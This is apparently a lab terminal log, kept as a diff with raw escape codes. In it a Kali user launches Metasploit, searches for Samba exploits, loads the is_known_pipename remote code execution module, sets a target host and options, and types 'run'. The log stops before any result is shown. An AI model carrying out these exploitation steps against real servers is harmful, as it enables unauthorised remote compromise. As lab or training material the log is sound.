@@ -1,0 +1,53 @@
+]133;A[1;34mkali[0m@[1;34mlab[0m:~$ ]133;Bmsfconsole -q -x 'banner'
+]133;C                                                  
+     .~+P``````-o+:.                                      -o+:.
+.+oooyysyyssyyssyddh++os-`````                        ```````````````          `
++++++++++++++++++++++++sydhyoyso/:.````...`...-///::+ohhyosyyosyy/+om++:ooo///o
+++++///////~~~~///////++++++++++++++++ooyysoyysosso+++++++++++++++++++///oossosy
+--.`                 .-.-...-////+++++++++++++++////////~~//////++++++++++++///
+                                `...............`              `...-/////...`
+
+       =[ metasploit v6.4.38-dev                          ]
++ -- --=[ 2466 exploits - 1273 auxiliary - 431 post       ]
++ -- --=[ 1478 payloads - 49 encoders - 13 nops           ]
++ -- --=[ 9 evasion                                       ]
+
+Metasploit Documentation: https://docs.metasploit.com/
+
+[4mmsf6[0m > search type:exploit samba
+
+Matching Modules
+================
+
+   #  Name                                          Disclosure Date  Rank       Check  Description
+   -  ----                                          ---------------  ----       -----  -----------
+   0  exploit/linux/samba/[45msamba[0m_symlink_traversal      2010-02-04       normal     No     [45mSamba[0m Symlink Directory Traversal
+   1  exploit/multi/samba/usermap_script             2007-05-14       [32mexcellent[0m  No     [45mSamba[0m "username map script" Command Execution
+   2  exploit/linux/samba/is_known_pipename          2017-03-24       [32mexcellent[0m  Yes    [45mSamba[0m is_known_pipename() Arbitrary Module Load
+
+
+Interact with a module by name or index. For example info 2, use 2 or use exploit/linux/samba/is_known_pipename
+
+[4mmsf6[0m > use 22 [K2
+[[1;34m*[0m] No payload configured, defaulting to cmd/unix/interact
+[4mmsf6[0m exploit([1;31mlinux/samba/is_known_pipename[0m) > set RHOSTS 192.0.2.10
+RHOSTS => 192.0.2.10
+[4mmsf6[0m exploit([1;31mlinux/samba/is_known_pipename[0m) > show options
+
+Module options (exploit/linux/samba/is_known_pipename):
+
+   Name            Current Setting  Required  Description
+   ----            ---------------  --------  -----------
+   RHOSTS          192.0.2.10       yes       The target host(s), see https://docs.metasploit.com/docs/using-metasploit/basics/using-metasploit.html
+   RPORT           445              yes       The SMB service port (TCP)
+   SMB_FOLDER                       no        The directory to use within the writeable SMB share
+   SMB_SHARE_NAME                   no        The name of the SMB share containing a writeable directory
+
+
+Exploit target:
+
+   Id  Name
+   --  ----
+   0   Automatic (Interact)
+
+[4mmsf6[0m exploit([1;31mlinux/samba/is_known_pipename[0m) > [K[4mmsf6[0m exploit([1;31mlinux/samba/is_known_pipename[0m) > show options[46C[Krun
